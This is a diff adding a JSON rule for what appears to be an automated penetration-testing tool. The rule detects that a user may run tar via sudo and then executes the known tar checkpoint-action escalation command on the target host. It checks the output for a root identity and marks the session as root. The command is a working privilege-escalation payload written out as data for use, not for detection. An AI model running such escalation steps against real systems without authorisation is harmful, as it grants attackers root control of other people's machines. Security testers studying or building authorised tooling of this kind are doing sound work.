@@ -1,0 +1,55 @@
+{
+  "id": "DD-ESC-SUDO-TAR-001",
+  "name": "sudo tar yields a root identity",
+  "phase": "escalate",
+  "severity": "high",
+  "tags": [
+    "privesc",
+    "sudo",
+    "gtfobins",
+    "tar"
+  ],
+  "oracle": "stdout contains uid=0(root) after the sudo payload",
+  "references": [
+    "https://gtfobins.github.io/gtfobins/tar/"
+  ],
+  "when": {
+    "all": [
+      {
+        "fact": "session.privilege",
+        "op": "eq",
+        "value": "user"
+      },
+      {
+        "fact": "host.sudo",
+        "op": "contains",
+        "value": "/usr/bin/tar"
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-privesc",
+      "kind": "privesc",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "sudo tar -cf /dev/null /etc/passwd --checkpoint=1 --checkpoint-action=exec=id",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "root",
+      "from": "stdout",
+      "regex": "uid=0\\(root\\)"
+    }
+  ],
+  "emit": {
+    "session": {
+      "privilege": "root"
+    }
+  },
+  "node": "privesc"
+}
